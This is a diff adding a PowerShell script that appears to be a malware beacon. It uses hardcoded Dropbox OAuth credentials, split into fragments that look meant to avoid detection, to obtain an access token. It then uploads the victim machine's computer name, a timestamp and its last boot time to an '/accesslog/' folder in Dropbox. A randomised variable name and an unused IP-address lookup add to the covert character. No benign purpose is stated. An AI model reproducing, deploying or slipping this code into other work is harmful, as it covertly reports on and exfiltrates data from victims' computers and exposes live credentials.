@@ -1,0 +1,46 @@
+Function PostBinary {
+		param(
+			[byte[]]$bytes,
+			[string]$name
+		)
+		
+		$updata = [System.Text.Encoding]::GetEncoding("iso-8859-1").GetString($bytes);
+		$uploadUrl = "https://content.dropboxapi.com/2/files/upload"
+		$clientID = "3iyp1n"
+        $clientID = $clientID + "fnuj6mt"
+        $clientSecret = "cwpih8b5"
+        $clientSecret = $clientSecret + "x2trw8r"
+        $refreshToken = "PQsiLxKy8wkAAAAAAAAAAfhCcSSfJfq03" 
+        $refreshToken = $refreshToken + "atmw9qDny8lh2JfFoXf6KPfodZpsWYL"
+        $body = @{
+          grant_type = "refresh_token"
+          refresh_token = $refreshToken
+          client_id = $clientID
+          client_secret = $clientSecret
+        }
+    $tokenEndpoint = "https://api.dropboxapi.com/oauth2/token"
+    $response = Invoke-RestMethod -Uri $tokenEndpoint -Method Post -Body $body
+    $accessToken = ""
+    if ($response.access_token) {
+        $accessToken = $response.access_token
+        
+    } else {
+        
+    }
+       $ipAddress = (Get-NetIPAddress | Where-Object { $_.AddressFamily -eq 'IPv4' -and $_.InterfaceAlias -ne 'Loopback' }).IPAddress
+       $time_sata = Get-Date -Format "yyyy-MM-dd HH:mm:ss"
+	   $name = $name + $time_sata
+       
+       $headers = @{
+         "Authorization" = "Bearer $accessToken"
+         "Content-Type" = "application/octet-stream"
+         "Dropbox-API-Arg" = "{`"path`": `"/accesslog/$name`",`"mode`": `"add`"}"
+        }
+
+        
+        $response = Invoke-RestMethod -Method Post -Uri $uploadUrl -Headers $headers -Body $updata
+}
+$dateString = [string](Get-CimInstance Win32_OperatingSystem).LastBootUpTime
+$bytes = [System.Text.Encoding]::UTF8.GetBytes($dateString)
+$cyhwjehbf = Get-Date -Format "MMdd_HHmm"
+PostBinary -bytes $bytes -name "$env:COMPUTERNAME--$cyhwjehbf.txt"
